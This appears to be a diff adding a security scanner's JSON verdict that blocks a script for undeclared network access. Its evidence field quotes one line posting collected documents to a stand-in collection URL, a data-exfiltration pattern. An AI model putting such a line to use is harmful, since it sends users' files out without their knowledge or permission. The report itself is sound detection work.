@@ -1,0 +1,27 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M2"
+  ],
+  "declared_permissions": [
+    "fs.read"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 9,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", data=\"\\n\".join(docs))",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
